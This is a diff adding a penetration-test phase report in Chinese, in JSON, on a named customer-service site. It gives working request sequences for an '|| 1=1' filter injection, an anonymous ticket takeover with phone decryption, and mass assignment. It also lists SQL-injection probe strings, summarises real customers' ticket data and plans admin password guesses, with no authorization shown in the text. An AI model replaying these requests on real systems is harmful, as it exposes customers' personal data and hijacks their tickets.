@@ -1,0 +1,157 @@
+{
+ "phase": "phase5-tx-visitor-idor",
+ "date": "2026-12-17",
+ "guide": "pentest-stuck-qna Q04（接口清单）/ Q07（立足点决策）/ Q22（未授权面）",
+ "target": "txzxkf.com (38.55.99.8)",
+ "egress": "本机直连 123.88.240.169（单线程 ≤2.5 req/s）",
+ "identity_model": {
+  "visitor_token": "POST /api/collections/rcs_users/records 匿名创建访客记录，返回记录 id 即访客令牌（localStorage rcs_user_token）",
+  "required_headers": {
+   "x-rcs-visitor": "<rcs_users 记录 id>",
+   "x-rcs-client": "web",
+   "x-rcs-gate": "空字符串（必须存在）",
+   "x-rcs-epoch": "50（来自 GET /api/rcs/data/epoch）"
+  },
+  "visitor_readable_collections": ["tickets", "messages", "rcs_users（仅单条自身）"],
+  "blocked_collections": ["rcs_users 列表", "rcs_visits", "rcs_uploads", "rcs_replies", "rcs_notes", "rcs_settings", "rcs_admins (403 forbidden)"]
+ },
+ "summary": {
+  "headline": "访客工单接口 filter 表达式注入 + 未绑定工单接管：匿名可枚举全站工单，并接管 user_id 为空的工单后经 privacy/ticket 取明文手机号",
+  "verified_real_impact": "只读列出 5 张真实工单（全部 user_id 为空，其中 2 张含手机号密文+后四位 7106，1 张含归属客服/渠道码 xnvnnufu）；未对真实工单执行接管/解密。",
+  "demo": "用本次创建的两张测试工单验证接管链：V2 建单 → V1 PATCH user_id 接管 → privacy/ticket 返回明文 13900000000；原属访客随后 401。",
+  "admin_access": "未取得管理员 gate；所有 /api/rcs 管理接口与 rcs_admins 集合仍 401/403；本轮 login-submit 0 次。"
+ },
+ "findings": [
+  {
+   "id": "TX-01",
+   "severity": "high",
+   "title": "访客端工单列表 filter 校验可被 `|| 1=1` 注入绕过，匿名读取全站工单",
+   "endpoint": "GET /api/collections/tickets/records?perPage=50&filter=<expr>",
+   "headers": "x-rcs-visitor: <自有访客id>; x-rcs-client: web; x-rcs-gate: ''; x-rcs-epoch: 50",
+   "auth_required": false,
+   "mechanism": "网关仅检查 filter 字符串中包含 user_id='<自己的访客id>'，随后把表达式原样交给 PocketBase 执行；追加 `|| 1=1` 即返回全表。",
+   "proof": {
+    "baseline": "filter=user_id='<V1>' -> 200 totalItems=1",
+    "injected": "filter=user_id='<V1>' || 1=1 -> 200 totalItems=6（5 张真实工单 + 1 张自有测试工单）",
+    "rejected": "filter=user_id!='<V1>' 或 1=1 -> 401",
+    "leaked_fields": ["id", "ticket_no", "status", "reason", "user_id", "contact_phone(e1:密文)", "phone_tail", "minor_profile", "screenshot_url", "owner", "owner_code", "owner_name", "admin_note", "recharge_amount", "refund_amount", "approved_amount", "last_message_at", "created", "handled", "work_cleared", "unread_agent", "unread_customer"],
+    "real_tickets_stats": {
+     "count": 5,
+     "user_id_empty": 5,
+     "with_phone_cipher": 2,
+     "phone_tail": "7106",
+     "with_owner": 1,
+     "owner_record": "uxehcu9sp24loaj",
+     "owner_code": "xnvnnufu",
+     "with_admin_note": 0,
+     "with_screenshot": 0,
+     "time_range_utc": "2026-12-15 15:53:44 ~ 2026-12-17 04:51:38"
+    }
+   },
+   "impact": "匿名即可批量获取全部工单号、原因、状态、分配客服/渠道码、金额、手机号密文与后四位、内部备注字段；为 TX-02 提供接管目标。",
+   "recommendations": [
+    "禁止客户端直接传入原始 filter 拼接；由网关/数据库强制追加当前访客归属条件（常量或参数化）。",
+    "对 filter 字段与语法做白名单校验，拒绝 ||、or、括号扩权、子查询等。",
+    "改为专用只读接口，仅返回当前访客自己的工单且字段最小化（过滤 admin_note/owner/owner_code/金额等内部字段）。"
+   ],
+   "evidence": ["evidence/tx_visitor_filter_injection.json", "evidence/tx_tickets_leak_full.json"]
+  },
+  {
+   "id": "TX-02",
+   "severity": "high",
+   "title": "未绑定工单可被任意访客 PATCH user_id 接管，随后 privacy/ticket 返回明文手机号",
+   "endpoints": ["PATCH /api/collections/tickets/records/{id}", "POST /api/rcs/privacy/ticket?id={id}"],
+   "auth_required": false,
+   "mechanism": "网关允许任意访客 PATCH 任意 user_id 为空的工单；把 user_id 改为自己的访客 id 即完成接管；privacy/ticket 只校验工单归属访客，随后解密 contact_phone/minor_profile。",
+   "proof": {
+    "step1": "V2 创建 T2 93gfmexo7i1099s（user_id=''，contact_phone=13900000000）-> 200",
+    "step2": "V1 GET T2 -> 401",
+    "step3": "V1 PATCH T2 {\"user_id\":\"<V1>\"} -> 200",
+    "step4": "V1 GET T2 -> 200；V2 GET T2 -> 401",
+    "step5": "V1 POST /api/rcs/privacy/ticket?id=T2 -> 200 {\"contact_phone\":\"13900000000\",\"minor_profile\":\"\"}",
+    "control_bound_ticket": "V2 访问 V1 已绑定工单 -> 401/403 无权查看；对未绑定真实工单 V1 调 privacy/ticket -> 403（未泄露）",
+    "real_tickets": "5 张真实工单 user_id 均为空；仅做机制验证，未对真实工单执行接管"
+   },
+   "impact": "匿名可将全站未绑定工单占为己有，读取完整工单并解密客户明文手机号/未成年人资料；原属客户失去工单访问权（数据泄露 + 业务劫持）。",
+   "recommendations": [
+    "创建工单时由服务端写入访客归属并签发一次性绑定凭证；PATCH user_id 必须校验该凭证/会话签名。",
+    "privacy/ticket 校验与工单关联的会话凭证，而非仅比较可被篡改的 user_id。",
+    "服务端字段白名单，禁止客户端修改 user_id。"
+   ],
+   "evidence": ["evidence/tx_ticket_claim_test.json", "evidence/tx_visitor_ticket_ownership.json", "evidence/tx_privacy_unbound_probe.json"]
+  },
+  {
+   "id": "TX-03",
+   "severity": "medium",
+   "title": "访客对自有工单可任意字段赋值（mass assignment：admin_note/status/handled/金额/归属等）",
+   "endpoint": "PATCH /api/collections/tickets/records/{own_ticket_id}",
+   "auth_required": false,
+   "proof": "V1 PATCH T2 {\"admin_note\":\"zz_probe_massassign\"} -> 200 且字段生效，随后还原为空；PATCH {\"reason\":\"zz_probe 测试工单（可忽略）\",\"status\":\"rejected\",\"handled\":true} -> 200 三字段均生效。",
+   "writable_fields_inferred": ["admin_note", "status", "handled", "reason", "contact_phone", "minor_profile", "screenshot_url", "recharge_amount", "refund_amount", "approved_amount", "owner", "owner_code", "owner_name", "work_cleared", "unread_agent", "unread_customer", "user_id"],
+   "impact": "访客可伪造已处理/已驳回/退款金额、篡改归属客服或渠道码（分佣/统计）、写内部备注；若后台审核/对账信任这些字段存在业务欺诈与运营数据污染风险。",
+   "recommendations": ["PATCH 字段白名单（仅联系手机号/未成年人资料等必要项）", "状态机校验与金额/归属字段仅服务端管理员可写"],
+   "evidence": ["evidence/tx_ticket_expand_massassign.json", "evidence/tx_test_ticket_mark.json"]
+  },
+  {
+   "id": "TX-04",
+   "severity": "low",
+   "title": "PocketBase 默认 users 集合保留开放注册（可匿名注册/auth-with-password 取 JWT）",
+   "endpoints": ["POST /api/collections/users/records", "POST /api/collections/users/auth-with-password"],
+   "auth_required": false,
+   "proof": "匿名 POST 注册 zz_probe 用户 -> 200 返回 _pb_users_auth_ 记录 id=4ldog5ws0jvuu09；auth-with-password -> 200 返回 HS256 JWT（type=auth, collectionId=_pb_users_auth_, exp 30 天）。带 token：GET /api/collections/users/records 仅见自身；GET /api/collections 403；/api/collections/tickets/records 仍 401；x-rcs-gate/Authorization 访问 /api/rcs/* 均 401。",
+   "impact": "仅默认集合开放注册与潜在垃圾注册/邮箱占用；与 RCS 业务鉴权未打通，无数据或功能影响。",
+   "cleanup": "DELETE /api/collections/users/records/4ldog5ws0jvuu09（带其 token）-> 204；再 auth-with-password -> 400 Failed to authenticate.",
+   "recommendations": ["关闭未使用的 users 集合注册（createRule 置 nil 或删除集合）"],
+   "evidence": ["evidence/tx_users_signup_probe.json", "evidence/tx_users_auth_probe.json", "evidence/tx_pb_token_access_probe.json", "evidence/tx_cleanup_attempts.json"]
+  }
+ ],
+ "observations": [
+  {
+   "id": "TX-OBS-4",
+   "title": "管理端登录防护现状：验证码仅前端校验；fails=6 不清零，登录锁定到期后任何一次失败会立即再锁 900s",
+   "detail": "POST /api/rcs/lock-state（只读）返回 {\"enabled\":true,\"fails\":6,\"lockedUntil\":1797499900068}（09:31:40 UTC 已过期）。登录页含 canvas 验证码与“提交太快了”提示，但 phase3 的 login-submit 请求未带验证码且被正常处理 → 服务端不校验验证码。因全局锁定且失败不清零，仍不可爆破；本轮 0 次 login-submit，未再触发锁定。"
+  },
+  {
+   "id": "TX-OBS-5",
+   "title": "PocketBase 版本线索与公开 CVE 对照",
+   "detail": "错误体含 status 字段（{\"data\":{},\"message\":\"...\",\"status\":401}）、collectionId=_pb_users_auth_、auth-methods 404 → 版本 ≥0.23。2026 公开 CVE：CVE-2026-82410（<0.39.7 worker panic DoS，CVSS 8.7，仅可用性）、CVE-2026-44166（<0.37.4 OAuth2 预劫持，需 OAuth2 启用且知道邮箱；本站未启用）。无直接接管路径，未取得精确版本，不建议对生产碰 DoS。"
+  }
+ ],
+ "negative_results": [
+  "静态/源码泄露：16 个 JS .map 与 /.git/、/.env、/package.json、/go.mod、/Dockerfile、/nginx.conf、/backup.zip、/api/rcs/{health,version,config,info,ping,debug,status,public,settings} 等 47 条全部 404；/assets/ 403；/manifest.json 200（PWA 清单，仅标题/图标）；其余落 SPA 回退页。",
+  "x-rcs-gate 伪造（1/true/null/undefined/admin/0/Bearer null/空）访问 /api/rcs/me 全部 401。",
+  "X-Forwarded-For / X-Real-IP 伪造：/api/rcs/block-check 仍返回真实出口 IP 123.88.240.169，不信任转发头。",
+  "links/verify?code=、ref/check?code= 注入探针（' \" % ' OR 1=1--）响应恒定（400 缺少 code / 404 没有挂到账号 / valid:false），无报错、无差异；xnvnnufu 码已失效（/kf/xnvnnufu 返回“这条链接已失效”）。",
+  "privacy/ticket：已绑定他人工单 403 无权查看；3 张未绑定真实工单 403；不存在 id 404 工单不存在（ID 15 位随机不可枚举）。",
+  "访客对其他集合 filter 注入（rcs_users/rcs_visits/rcs_uploads/rcs_replies/rcs_notes/rcs_settings 带 || 1=1）全部 401；messages 当前 totalItems=0（ticket='<T1>' || 1=1 仍 0）。",
+  "tickets expand=owner/user_id/owner,user_id：响应无 expand 数据，未泄露关联记录。",
+  "/api/collections/users/auth-methods -> 404；/_/ 与 /api/collections/_superusers -> nginx 404；/api/collections/rcs_admins/records -> 403 forbidden。",
+  "管理面 /api/rcs/* 与 /api/collections/{tickets,messages,rcs_*} 无 gate 仍 401；未取得管理员会话。"
+ ],
+ "limitations": [
+  "为不改动真实客户数据，未对 5 张真实工单执行 PATCH 接管/解密；TX-02 的明文手机号结论仅基于自有测试工单演示，真实工单仅确认 user_id 为空与手机号密文/后四位存在。",
+  "messages 集合当前为空，无法验证消息内容的 filter 注入越权（同一网关与 tickets 同源，待有消息后复测）。",
+  "未测 rcs_uploads 上传/文件匿名读取面与 /api/files/rcs_uploads 访问控制。",
+  "未测试工单截图/通知/导出等二次功能；未测试管理端 gate token 结构与签名算法。",
+  "管理端登录锁定状态未清零，未再做任何口令尝试。"
+ ],
+ "cleanup": {
+  "pb_test_user_deleted": "4ldog5ws0jvuu09 -> DELETE 204，再认证 400",
+  "visitor_records_left": ["wvnj5nfobf3u6j2", "7dhzvvyjownn8lw"],
+  "test_tickets_left": [
+   {"id": "gupwc8nxd7y87t1", "ticket_no": "TK20261217891653", "marked": "reason=zz_probe 测试工单（可忽略）, status=rejected, handled=true, user_id=wvnj5nfobf3u6j2"},
+   {"id": "93gfmexo7i1099s", "ticket_no": "TK20261217027412", "marked": "reason=zz_probe 测试工单（可忽略）, status=rejected, handled=true, user_id=wvnj5nfobf3u6j2"}
+  ],
+  "delete_attempts": "tickets/rcs_users DELETE 均 401（访客无删除权限），需运营方管理端清理",
+  "real_tickets_untouched": true,
+  "login_attempts_this_phase": 0
+ },
+ "next_steps": [
+  "只读复测 TX-01：统计是否新增含 admin_note/截图/手机号的真实工单（不接管）。",
+  "messages 有数据后复测 filter=ticket='<自有>' || 1=1 的越权读取（预计同源）。",
+  "测试访客 rcs_uploads multipart 上传与 /api/files/rcs_uploads/<id>/<file> 匿名访问、类型校验。",
+  "管理端 gate token 结构（gate/exp）、/api/rcs/admins/update、agents/*、links/request|decide 越权与 epoch 校验。",
+  "登录面暂缓：当前 fails=6，需等待运营清零后再评估单次候选口令，避免再次锁定。",
+  "整改清单：TX-01/02/03/04 + TX-OBS-4。"
+ ]
+}
